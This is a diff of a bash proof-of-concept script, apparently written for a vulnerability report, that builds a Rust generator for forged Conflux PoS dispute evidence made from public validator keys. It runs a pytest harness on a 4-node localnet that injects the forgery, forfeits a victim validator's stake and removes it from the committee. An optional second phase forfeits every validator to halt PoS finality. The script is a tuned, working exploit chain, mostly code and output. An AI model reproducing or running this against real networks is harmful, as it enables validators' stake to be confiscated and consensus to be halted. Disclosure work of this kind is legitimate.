@@ -1,42 +1,45 @@
 #!/usr/bin/env bash
 # ============================================================================
 # poc.sh — Conflux PoS Forged-Dispute Stake Forfeiture (Finding 1)
-# Harness RACE11 = faithful reproduction of the RACE6 Phase-1 configuration
-# that PASSED with clean attribution (commit at attempt 24, OK=1104 ERR=0,
-# only the victim changed, victim excluded from the next-term committee).
+# Reproducible 4-node localnet confirmation. Harness RACE14.
 #
-# WHY THIS EXACT CONFIGURATION (evidence from 10 prior runs):
-#   Cross-node force-voting is LOAD-BEARING. Every run that committed forced
-#   ALL nodes to vote for the SAME block (node0's chosen). Every run without
-#   it stalled: RACE v1, RACE4, and RACE10 (own-chosen only) all froze the
-#   block tree and never committed. RACE10 measured it directly:
-#       tree_h=2 for all 150 attempts
-#       own-chosen force-votes per node = {0:2, 1:2, 2:2, 3:2}
-#   i.e. chosen existed only twice per node, then nothing ever again.
+# RECIPE (derived from 13 instrumented runs; only RACE3 / RACE6-phase1 landed):
+#   1. high shot density (~45 force_propose/s). RACE12 fired 2/s and grep
+#      proved all 150 Dispute log lines were RPC ingress, ZERO inside blocks.
+#   2. retries on the same round (fresh timestamp per call). RACE4's permanent
+#      dedup gave 48 shots and no commit.
+#   3. wide round window ABOVE the tree top. RACE5 required parent at round-1
+#      and therefore only ever targeted h+1 (stale).
+#   4. force-vote the chosen proposal EVERY attempt. Without it (RACE4/RACE10)
+#      no QC forms and the block tree freezes.
+#   Residual variance is intrinsic to the debug hook -> the runner boots a
+#   FRESH network per attempt and keeps the first clean PASS.
 #
-#   The trade-off is intrinsic to the hook: forcing a node to vote for a
-#   block it did not choose conflicts with its own honest vote at that round
-#   = REAL equivocation, which the protocol correctly punishes (RACE8/RACE9
-#   collateral). A clean run happens when all nodes had already converged on
-#   the same chosen block, so the forced vote is an identical re-broadcast.
-#   That is what RACE6 achieved. This script reproduces it and ASSERTS clean
-#   attribution, so a PASS always means an uncontaminated result.
+# FIXED: RACE13 died at collection with "cannot import name 'int_to_hex'".
+#        That helper is absent from this repo's util module; defined locally.
 #
-# SCOPE: one victim, no halt phase. Phase 1 alone is a complete PoC.
-# Run up to 3 times; keep the first PASS.
+# Env:
+#   POC_TRIES=4     fresh networks to try
+#   POC_VRF_MAX=0   1 -> vrf_proposal_threshold = 2^256-1, the config upstream's
+#                   own tests/pos/force_propose_test.py uses. Default 0 = the
+#                   unmodified default that RACE3/RACE6 passed on.
+#   POC_PHASE2=0    1 -> also dispute the remaining validators + halt watch
 # ============================================================================
 set -euo pipefail
 ROOT_DIR="$(cd "$(dirname "${BASH_SOURCE[0]}")" && pwd)"
 cd "$ROOT_DIR"; export ROOT_DIR
+export POC_VRF_MAX="${POC_VRF_MAX:-0}"
+export POC_PHASE2="${POC_PHASE2:-0}"
+TRIES="${POC_TRIES:-4}"
 OUT="$ROOT_DIR/poc-output"; mkdir -p "$OUT"
 
 echo "=================================================================="
 echo " Conflux PoS — FORGED-DISPUTE STAKE FORFEITURE (Finding 1)"
-echo " harness RACE11 (RACE6 Phase-1 reproduction, single victim)"
+echo " harness RACE14   vrf_max=$POC_VRF_MAX  phase2=$POC_PHASE2  tries=$TRIES"
 echo "=================================================================="
 
 echo "[1/6] Toolchain..."
-command -v cargo >/dev/null || { echo "ERROR: cargo missing"; exit 1; }
+command -v cargo >/dev/null || { echo "ERROR: cargo missing (https://rustup.rs)"; exit 1; }
 echo "    $(cargo --version)"
 
 echo "[2/6] Building conflux + pos-genesis-tool..."
@@ -47,7 +50,7 @@ test -x "$ROOT_DIR/target/release/pos-genesis-tool" || { echo "ERROR: pos-genesi
 
 echo "[3/6] Python environment..."
 if [ ! -d .venv ]; then
-  command -v uv >/dev/null || { echo "ERROR: install uv"; exit 1; }
+  command -v uv >/dev/null || { echo "ERROR: install uv (https://docs.astral.sh/uv/)"; exit 1; }
   uv venv --python 3.11
 fi
 # shellcheck disable=SC1091
@@ -61,7 +64,7 @@ if [ -f dev-support/requirements.txt ]; then
   fi
 fi
 
-echo "[4/6] Rust helper (JSON address + payload)..."
+echo "[4/6] Rust helper..."
 mkdir -p "$ROOT_DIR/tools/dispute_payload_gen/src"
 cat > "$ROOT_DIR/tools/dispute_payload_gen/Cargo.toml" <<'CARGO_EOF'
 [package]
@@ -78,9 +81,10 @@ bcs = "0.1"
 CARGO_EOF
 
 cat > "$ROOT_DIR/tools/dispute_payload_gen/src/main.rs" <<'RUST_EOF'
-//! Forged NIL-block Dispute payload (JSON) + the victim's 32-byte PoS address.
+//! LINK 1 of the exploit chain: forged Dispute built from PUBLIC keys only.
 //! Two NIL blocks, same epoch/round, DIFFERENT round-0 QC payloads.
-//! Round-0 QCs verify no signatures; no victim key material is used.
+//! Block::validate_signature delegates NIL blocks to QuorumCert::verify,
+//! whose round-0 fast path verifies no signatures. No victim key material.
 use consensus_types::{block::Block, quorum_cert::QuorumCert, vote_data::VoteData};
 use diem_crypto::{hash::{CryptoHash, HashValue}, ValidCryptoMaterialStringExt};
 use diem_types::{
@@ -121,43 +125,57 @@ fn main() {
 RUST_EOF
 ( cd "$ROOT_DIR/tools/dispute_payload_gen" && cargo build --release 2>&1 | tail -3 )
 
-echo "[5/6] Python test (RACE11)..."
+echo "[5/6] Python test (RACE14)..."
 cat > "$ROOT_DIR/integration_tests/tests/test_dispute_forfeit_poc.py" <<'PY'
 """
 LOCALNET CONFIRMATION — Finding 1: forged-dispute stake forfeiture.
 
-SCOPE
-  Authorization gates (mempool admission, proposal packing, execution) are
-  proven by the in-process Rust PoC with its CIP-173 negative control. THIS
-  run proves the same payload lands and commits in a real 4-node network.
-  Delivery uses test_posForcePropose: submission channel only.
+THE FIVE LINKS, AND WHERE EACH IS PROVEN
+  1. forged Dispute from PUBLIC keys only  -> Rust helper (two NIL blocks,
+     round-0 QCs, no signatures). Victim contributes nothing but registry keys.
+  2. delivery channel                      -> test_posForcePropose, an upstream
+     test utility. It substitutes the SUBMISSION CHANNEL only; the payload is
+     wrapped, signed by a registered validator, broadcast, voted and committed.
+  3. payload verification in vote/packing  -> no membership/signature check is
+     added on this path; proven deterministically by the in-process PoC.
+  4. execution (forfeit + unlock suppress) -> availableVotes 2000 -> 0 here;
+     UnlockEvent suppression proven by the in-process PoC STEP 4.
+  5. committee exclusion / halt            -> victim absent from the next-term
+     committee here; optional PHASE 2 watches the halt on a live chain.
 
-CONFIGURATION = RACE6 PHASE 1 (the run that passed with clean attribution)
-  * ALL nodes may propose; retries allowed (fresh timestamp per call)
-  * targets = {h} + h+1..h+10 + live-round hints
-  * force-vote node0's chosen proposal on ALL nodes, EVERY attempt
-    -> this is what forms the QC; removing it freezes the chain (RACE10)
-  * voting is NEVER stopped (stop_voting freezes safety-rules/pacemaker)
-
-ATTRIBUTION
-  A forced vote for a block a node did not choose would conflict with its
-  own honest vote = real equivocation, which the protocol correctly punishes.
-  A clean run occurs when all nodes had already converged on the same chosen
-  block. This test ASSERTS that only the victim changed, so a PASS always
-  means an uncontaminated result. If it fails on collateral, re-run.
+WHY THIS EXACT INJECTION SHAPE
+  Only RACE3 and RACE6-phase1 ever landed. Both fire a WIDE window of rounds
+  ABOVE the tree top, from every node, EVERY attempt (fresh timestamp per call),
+  and force-vote the chosen proposal each attempt so a QC forms. Runs missing
+  any one of these froze: RACE4 (permanent dedup, 48 shots), RACE5 (parent at
+  round-1 -> only h+1), RACE10 (own-chosen votes -> tree frozen at 2),
+  RACE12 (2 shots/s -> grep showed all 150 Dispute lines were RPC ingress,
+  zero inside any block).
 """
-import os, re, json, subprocess, time, datetime, pytest
+import os, re, json, shutil, subprocess, time, datetime, pytest
 from integration_tests.test_framework.framework_templates import DefaultPoSFramework
 from integration_tests.test_framework.util import wait_until, connect_sample_nodes, sync_blocks
 from integration_tests.test_framework.mininode import start_p2p_connection
 
-HARNESS = "RACE11 (RACE6 Phase-1 reproduction, single victim)"
+# Absent from this repo's util module; only needed when POC_VRF_MAX=1.
+def int_to_hex(x):
+    return hex(x)
+
+VRF_MAX = os.environ.get("POC_VRF_MAX", "0") == "1"
+PHASE2 = os.environ.get("POC_PHASE2", "0") == "1"
+HARNESS = f"RACE14 vrf_max={VRF_MAX}"
 WINDOW = 10
+MAX_ATTEMPTS = 70
 
 
-class PoC(DefaultPoSFramework):
+class DisputeForfeitPoC(DefaultPoSFramework):
     def set_test_params(self):
-        super().set_test_params()      # 4 nodes, default config => CIP-173 inert
+        super().set_test_params()          # 4 nodes, pos_round_per_term=10
+        if VRF_MAX:
+            # Mirrors upstream tests/pos/force_propose_test.py. Disclosed in
+            # the banner because it is NOT the mainnet default.
+            self.conf_parameters["vrf_proposal_threshold"] = \
+                '"{}"'.format(int_to_hex(int(2 ** 256 - 1)))
 
     def setup_network(self):
         self.setup_nodes()
@@ -168,7 +186,7 @@ class PoC(DefaultPoSFramework):
 
 @pytest.fixture(scope="module")
 def framework_class():
-    return PoC
+    return DisputeForfeitPoC
 
 
 def gen(bls, vrf, epoch, rnd):
@@ -191,33 +209,36 @@ def test_dispute_forfeit_poc(network):
     def banner(s):
         print("\n" + "=" * 78 + f"\n{s}\n" + "=" * 78, flush=True)
 
-    def live_round():
+    def tail(n):
         try:
             with open(poslog, "rb") as f:
                 f.seek(0, 2); size = f.tell()
-                f.seek(max(0, size - 300_000))
-                tail = f.read().decode("utf-8", "ignore")
-            hits = re.findall(r'"round"\s*:\s*(\d+)', tail) + \
-                   re.findall(r'\bround:\s*(\d+)', tail)
-            return int(hits[-1]) if hits else None
+                f.seek(max(0, size - n))
+                return f.read().decode("utf-8", "ignore")
         except Exception:
-            return None
+            return ""
 
-    banner(f"FINDING 1 — 4-node localnet confirmation\nharness: {HARNESS}")
-    print("SCOPE: gates proven in-process (with CIP-173 control); this run proves")
-    print("       live landing/commit. Delivery = test hook (channel only).", flush=True)
+    def dispute_counts():
+        """DECISIVE discriminator: Dispute renderings in RPC ingress vs
+        inside block/vote/execution rendering."""
+        lines = tail(4_000_000).splitlines()
+        ing = sum(1 for l in lines if "Dispute" in l and "process_test_command" in l)
+        blk = sum(1 for l in lines if "Dispute" in l and "process_test_command" not in l)
+        return ing, blk
 
-    client.generate_empty_blocks(60)
-    wait_until(lambda: int(client.pos_status()["epoch"], 0) >= 2, timeout=180)
+    def live_round():
+        t = tail(300_000)
+        hits = re.findall(r'"round"\s*:\s*(\d+)', t) + re.findall(r'\bround:\s*(\d+)', t)
+        return int(hits[-1]) if hits else None
 
-    raw = json.load(open(os.path.join(network.options.tmpdir, "initial_nodes.json")))
-    infos = raw["initial_nodes"] if isinstance(raw, dict) else raw
-    epoch = int(client.pos_status()["epoch"], 0)
-    victims = []
-    for i, v in enumerate(infos):
-        g = gen(v["bls_key"], v["vrf_key"], epoch, 2)
-        victims.append({"i": i, "addr": g["address"], "payload": g["payload"]})
-    print(f"\nregistered validators: {len(victims)}   payload epoch: {epoch}", flush=True)
+    def tree_state():
+        blocks = client.pos_get_consensus_blocks()
+        by_round = {}
+        if isinstance(blocks, list):
+            for x in blocks:
+                if isinstance(x, dict) and "hash" in x and "round" in x:
+                    by_round[int(x["round"], 16)] = x["hash"]
+        return by_round
 
     def acct(a): return client.pos_get_account(a)["status"]
     def avail(a): return int(acct(a)["availableVotes"], 0)
@@ -244,12 +265,55 @@ def test_dispute_forfeit_poc(network):
         except Exception:
             return None
 
+    def forensics(reason):
+        ing, blk = dispute_counts()
+        print(f"\n---- FORENSICS ({reason}) ----", flush=True)
+        print(f"  dispute_ingress={ing}  dispute_in_block={blk}", flush=True)
+        if blk == 0:
+            print("  >>> payload NEVER entered a block: every Dispute rendering is")
+            print("      RPC ingress. Delivery/targeting issue, NOT a rejection by")
+            print("      verify_dispute. Re-run (fresh network).")
+        else:
+            print("  >>> payload DID reach block rendering; non-ingress lines:")
+            for l in tail(4_000_000).splitlines():
+                if "Dispute" in l and "process_test_command" not in l:
+                    print("  | " + l[-200:])
+        try:
+            shutil.copyfile(poslog, os.path.join(os.environ["ROOT_DIR"],
+                                                 "poc-output", "node0-pos.log"))
+            print("  full pos.log -> poc-output/node0-pos.log")
+        except Exception as e:
+            print(f"  (pos.log copy failed: {e})")
+        print("  --------------------------------", flush=True)
+
+    banner(f"FINDING 1 — 4-node localnet confirmation\nharness: {HARNESS}")
+    print("SCOPE: links 1/3/4 proven deterministically by the in-process PoC")
+    print("       (with CIP-173 negative control). This run proves links 2/5 on")
+    print("       a live network: delivery via the upstream test hook, commit,")
+    print("       forfeit, and exclusion from the next-term committee.")
+    if VRF_MAX:
+        print("CONFIG: vrf_proposal_threshold = 2^256-1 — the config upstream's")
+        print("        own tests/pos/force_propose_test.py uses. NOT mainnet default.")
+    else:
+        print("CONFIG: unmodified default (what RACE3 / RACE6 passed on).", flush=True)
+
+    client.generate_empty_blocks(60)
+    wait_until(lambda: int(client.pos_status()["epoch"], 0) >= 2, timeout=180)
+
+    raw = json.load(open(os.path.join(network.options.tmpdir, "initial_nodes.json")))
+    infos = raw["initial_nodes"] if isinstance(raw, dict) else raw
+    epoch = int(client.pos_status()["epoch"], 0)
+    victims = []
+    for i, v in enumerate(infos):
+        g = gen(v["bls_key"], v["vrf_key"], epoch, 2)
+        victims.append({"i": i, "addr": g["address"], "payload": g["payload"],
+                        "bls_key": v["bls_key"], "vrf_key": v["vrf_key"]})
+    print(f"\nregistered validators: {len(victims)}", flush=True)
+
     banner("BEFORE EXPLOIT — all four validators")
     before = snapshot(); show("accounts:", before)
     cb = committee()
-    print(f"\ncommittee members={len(cb['nodes'])} total_power={int(cb['totalVotingPower'],0)} "
-          f"quorum={int(cb.get('quorumVotingPower','0x0'),0)}")
-    print(f"pos_status: {json.dumps(client.pos_status())}", flush=True)
+    print(f"\ncommittee members={len(cb['nodes'])} total_power={int(cb['totalVotingPower'],0)}")
     v0 = victims[0]
     assert avail(v0["addr"]) > 0
 
@@ -257,37 +321,51 @@ def test_dispute_forfeit_poc(network):
     ok = err = 0
     samples = []
 
-    def sweep(max_attempts=70):
+    def sweep(plist, label, max_attempts=MAX_ATTEMPTS):
         nonlocal ok, err
+        cur_epoch = int(client.pos_status()["epoch"], 0)
         for attempt in range(max_attempts):
-            blocks = client.pos_get_consensus_blocks()
-            by_round = {}
-            if isinstance(blocks, list):
-                for x in blocks:
-                    if isinstance(x, dict) and "hash" in x and "round" in x:
-                        by_round[int(x["round"], 16)] = x["hash"]
+            if all(avail(p["addr"]) == 0 for p in plist):
+                return True, attempt + 1
+
+            by_round = tree_state()
+            t_wait = time.time()
+            while not by_round and time.time() - t_wait < 30:
+                time.sleep(1); client.generate_empty_blocks(2)
+                by_round = tree_state()
+            if not by_round:
+                forensics("no parent blocks after 30s")
+                pytest.fail("cannot derive any parent block")
+
             ch = chosen(node0)
             if isinstance(ch, dict) and "hash" in ch and "round" in ch:
                 by_round.setdefault(int(ch["round"], 16), ch["hash"])
-            if not by_round:
-                pytest.fail(f"cannot derive any parent block; raw={blocks}")
+
+            e_now = int(client.pos_status()["epoch"], 0)
+            if e_now != cur_epoch:
+                cur_epoch = e_now
+                for p in plist:
+                    p["payload"] = gen(p["bls_key"], p["vrf_key"], cur_epoch, 2)["payload"]
+                print(f"    epoch now {cur_epoch} -> payloads regenerated", flush=True)
 
             h = max(by_round)
             parent = by_round[h]              # highest block = HQC holder
             lr = live_round()
+            # RACE6-proven: h itself + a WIDE window above it + pacemaker hints.
             targets = {h} | set(range(h + 1, h + 1 + WINDOW))
             if lr is not None:
                 targets |= {lr - 1, lr, lr + 1}
             targets = sorted(r for r in targets if r > 0)
 
             if attempt == 0:
-                print(f"  tree rounds={sorted(by_round)} live_round={lr}")
+                print(f"  {label}: tree rounds={sorted(by_round)} live_round={lr}")
                 print(f"  parent={parent[:16]}.. targets={targets}", flush=True)
 
             for r in targets:
                 for n in nodes:
                     try:
-                        n.test_posForcePropose(hex(r), parent, [v0["payload"]])
+                        n.test_posForcePropose(hex(r), parent,
+                                               [p["payload"] for p in plist])
                         ok += 1
                         shots[(n.index, r)] = shots.get((n.index, r), 0) + 1
                     except Exception as e:
@@ -295,65 +373,68 @@ def test_dispute_forfeit_poc(network):
                         if len(samples) < 5:
                             samples.append(f"node{n.index} r={r}: {type(e).__name__}: {e}")
 
-            # LOAD-BEARING: all nodes vote for node0's chosen block, every attempt.
+            # LOAD-BEARING: all nodes vote node0's chosen block, EVERY attempt.
             c = chosen(node0)
             if isinstance(c, dict) and "hash" in c:
                 for n in nodes:
-                    try:
-                        n.test_posForceVoteProposal(c["hash"])
-                    except Exception:
-                        pass
+                    try: n.test_posForceVoteProposal(c["hash"])
+                    except Exception: pass
 
             client.generate_empty_blocks(2)
-            if avail(v0["addr"]) == 0:
+            if all(avail(p["addr"]) == 0 for p in plist):
                 return True, attempt + 1
             if (attempt + 1) % 10 == 0:
+                ing, blk = dispute_counts()
                 print(f"    attempt {attempt+1}/{max_attempts} ok={ok} err={err} "
-                      f"tree_h={h} live_round={live_round()}", flush=True)
+                      f"tree_h={h} live_round={live_round()} in_block={blk} "
+                      f"available={[avail(p['addr']) for p in plist]}", flush=True)
             time.sleep(0.1)
         return False, max_attempts
 
-    banner("ATTACK — forged dispute against node0 (public keys only)")
-    print(f"  victim = node0 {v0['addr']}")
-    print(f"  attack start UTC: {datetime.datetime.utcnow().isoformat()}", flush=True)
-    landed, att = sweep()
+    def report(att):
+        ing, blk = dispute_counts()
+        print(f"\nforce_propose OK={ok} ERR={err}  attempts={att}")
+        for s in samples:
+            print(f"  ERR: {s}")
+        print(f"  distinct (node,round) pairs={len(shots)}; "
+              f"rounds covered={sorted({r for _n, r in shots})}")
+        print(f"  dispute_ingress={ing}  dispute_in_block={blk}")
+        print("  NOTE: retries may differ by timestamp — a proposer-side artifact")
+        print("        of the debug hook. The victim signs nothing; evidence is")
+        print("        fabricated from its PUBLIC registry keys only.")
 
-    print(f"\nforce_propose OK={ok} ERR={err}  attempts={att}")
-    for s in samples:
-        print(f"  ERR: {s}")
-    print(f"  distinct (node,round) pairs={len(shots)}; "
-          f"rounds covered={sorted({r for _n, r in shots})}")
-    print("  NOTE: retries may differ by timestamp — a proposer-side artifact of")
-    print("        the debug hook. The victim signs nothing; evidence is fabricated.")
-    assert landed, "dispute never committed — read OK/ERR and rounds covered above"
+    banner("PHASE 1 — forged dispute against ONE validator (public keys only)")
+    print(f"  victim = node{v0['i']} {v0['addr']}")
+    print(f"  attack start UTC: {datetime.datetime.utcnow().isoformat()}", flush=True)
+    landed, att = sweep([v0], "node0")
+    report(att)
+    if not landed:
+        forensics("sweep exhausted")
+    assert landed, "dispute never committed — see FORENSICS above"
     print(f"  dispute COMMITTED at attempt {att}", flush=True)
 
-    banner("AFTER — clean attribution check")
-    after = snapshot(); show("accounts:", after)
+    banner("AFTER PHASE 1 — clean attribution check")
+    after1 = snapshot(); show("accounts:", after1)
     print("\nNOTE: forfeited() is still 0 here; it grows only at withdrawal")
     print("      maturity. The forfeit shows as availableVotes=0 plus")
     print("      exempt_from_forfeit being set (in-process PoC STEP 4).", flush=True)
-    assert avail(v0["addr"]) == 0, "victim must be forfeited"
-
+    assert avail(v0["addr"]) == 0
     collateral = [v["i"] for v in victims[1:]
-                  if int(after[v["addr"]]["availableVotes"], 0)
+                  if int(after1[v["addr"]]["availableVotes"], 0)
                   != int(before[v["addr"]]["availableVotes"], 0)]
     if collateral:
-        print(f"\nCOLLATERAL on nodes {collateral}. Those forfeits came from")
-        print("protocol-generated disputes: our payload addresses node0 only, and")
-        print("availableVotes=0 is reachable only via forfeit() <- Dispute execution.")
-        print("Cause: a forced vote for a block that node had not chosen conflicted")
-        print("with its own honest vote at that round = REAL equivocation, correctly")
-        print("punished. This is a harness artifact, NOT the fabricated evidence.")
-        print("RE-RUN: a clean run occurs when all nodes had already converged.")
-    assert not collateral, f"collateral change on nodes {collateral} — re-run for a clean result"
+        print(f"\nCOLLATERAL on nodes {collateral}: our payload addresses node0")
+        print("only, and availableVotes=0 is reachable only via forfeit() <-")
+        print("Dispute execution, so those forfeits came from protocol-generated")
+        print("disputes over REAL equivocation induced by the retry sweep.")
+        print("Harness artifact, not the fabricated evidence. RE-RUN.")
+    assert not collateral, f"collateral change on nodes {collateral} — re-run"
     print("\nattribution: ONLY the targeted validator changed. Clean.", flush=True)
 
-    banner("IMPACT — victim excluded from the next-term committee")
+    banner("IMPACT 1 — victim excluded from the next-term committee")
     ep0 = int(client.pos_status()["epoch"], 0)
     print(f"  epoch={ep0}; terms advance by PoS ROUNDS, not PoW blocks. Polling...", flush=True)
-    advanced = False
-    deadline = time.time() + 300
+    advanced = False; deadline = time.time() + 300
     while time.time() < deadline:
         client.generate_empty_blocks(20); time.sleep(2)
         if int(client.pos_status()["epoch"], 0) > ep0:
@@ -367,26 +448,95 @@ def test_dispute_forfeit_poc(network):
         print(f"    {json.dumps(nd)}")
     present = v0["addr"].replace("0x", "").lower() in json.dumps(ca).lower()
     print(f"\nvictim present in committee: {present}")
-    print("  (total_power is context only; it is NOT the attribution assertion.)", flush=True)
+    print("  (total_power is context only; NOT the attribution assertion.)", flush=True)
     assert not present, "victim re-elected despite forfeit"
+    print("\nIMPACT 1 CONFIRMED: availableVotes=0 -> excluded from next term.", flush=True)
 
+    if not PHASE2:
+        banner("RESULT")
+        print("  Forged NIL-block dispute committed on a live 4-node network.")
+        print("  Only the targeted validator changed; excluded from the next term.")
+        print("  Boundary: PoS unlock signal suppressed (in-process PoC STEP 4).")
+        print("            PoW-contract fund effects are out of scope here.\n", flush=True)
+        return
+
+    banner("PHASE 2 — dispute the remaining validators, then observe HALT")
+    rest = victims[1:]
+    l2, att2 = sweep(rest, "node1-3")
+    report(att2)
+    if not l2:
+        forensics("phase 2 sweep exhausted")
+    assert l2, "disputes against the remaining validators never committed"
+    after2 = snapshot(); show("accounts after all disputes:", after2)
+    assert all(avail(v["addr"]) == 0 for v in victims)
+
+    banner("IMPACT 2 — empty committee at the boundary -> PoS halt")
+    epA = int(client.pos_status()["epoch"], 0)
+    moved = False; deadline = time.time() + 300
+    while time.time() < deadline:
+        client.generate_empty_blocks(10); time.sleep(2)
+        if int(client.pos_status()["epoch"], 0) > epA:
+            moved = True; break
+    assert moved, "epoch never advanced after the forfeits — halt-watch meaningless"
+    epB = int(client.pos_status()["epoch"], 0)
+    print(f"  boundary reached: epoch {epA} -> {epB}", flush=True)
+    ca2 = committee()
+    n2 = len(ca2["nodes"]) if ca2 else -1
+    p2 = int(ca2["totalVotingPower"], 0) if ca2 else -1
+    print(f"  committee members={n2} total_power={p2}")
+    t_end = time.time() + 60
+    while time.time() < t_end:
+        client.generate_empty_blocks(10); time.sleep(3)
+    epC = int(client.pos_status()["epoch"], 0)
+    halted = (epC == epB)
+    print(f"  epoch after 60s watch = {epC}  halted={halted}", flush=True)
+    assert (n2 == 0 or p2 == 0) and halted, \
+        f"expected empty committee AND halt (members={n2} power={p2} halted={halted})"
     banner("RESULT")
-    print("  Forged NIL-block dispute committed on a live 4-node network.")
-    print("  Only the targeted validator changed; it is excluded from the next term.")
-    print("  Boundary: the PoS unlock signal is suppressed. Effects on funds held")
-    print("            by the PoW staking contract are out of scope here.\n", flush=True)
+    print("  All validators forfeited; empty committee; PoS finality STOPPED.\n", flush=True)
 PY
 
 if grep -q "Stopping honest proposing" "$ROOT_DIR/integration_tests/tests/test_dispute_forfeit_poc.py"; then
   echo "ERROR: old harness detected"; exit 1
 fi
-echo "    Test created"
+if grep -q "sync_blocks, int_to_hex)" "$ROOT_DIR/integration_tests/tests/test_dispute_forfeit_poc.py"; then
+  echo "ERROR: RACE13 import bug present"; exit 1
+fi
+python -c "from integration_tests.test_framework.util import wait_until, connect_sample_nodes, sync_blocks" \
+  || { echo "ERROR: framework imports unavailable"; exit 1; }
+echo "    Test created (self-checks passed)"
 
-echo "[6/6] Running..."
-set +e
-pytest -v -s "$ROOT_DIR/integration_tests/tests/test_dispute_forfeit_poc.py" \
-  --tb=short --conflux-nocleanup 2>&1 | tee "$OUT/localnet.txt"
-RC=${PIPESTATUS[0]}
-set -e
-echo ""; echo "exit=$RC   log: $OUT/localnet.txt"
-exit "$RC"
+echo "[6/6] Running — fresh 4-node network per attempt, up to $TRIES..."
+TEST="$ROOT_DIR/integration_tests/tests/test_dispute_forfeit_poc.py"
+PASS=0
+for i in $(seq 1 "$TRIES"); do
+  LOG="$OUT/attempt-$i.txt"
+  echo ""
+  echo "--- attempt $i/$TRIES   (log: $LOG) ---"
+  set +e
+  pytest -q -s "$TEST" --tb=short --conflux-nocleanup > "$LOG" 2>&1
+  RC=$?
+  set -e
+  grep -E "harness:|dispute COMMITTED|force_propose OK=|dispute_ingress=|attribution:|victim present in committee:|IMPACT 1 CONFIRMED|COLLATERAL|AssertionError" \
+       "$LOG" | sed 's/^/    /' || true
+  if [ "$RC" -eq 0 ]; then
+    echo "    >>> PASS on attempt $i"
+    cp "$LOG" "$OUT/PASS.txt"
+    PASS=1
+    break
+  fi
+  echo "    >>> failed (exit $RC)"
+done
+
+echo ""
+echo "=================================================================="
+if [ "$PASS" -eq 1 ]; then
+  echo " RESULT: clean live-network confirmation captured"
+  echo " evidence: $OUT/PASS.txt"
+else
+  echo " RESULT: no clean run in $TRIES attempts"
+  echo " logs: $OUT/attempt-*.txt   pos.log: $OUT/node0-pos.log"
+  echo " Read dispute_in_block: 0 => delivery/targeting; >0 => execution."
+fi
+echo "=================================================================="
+[ "$PASS" -eq 1 ] && exit 0 || exit 1
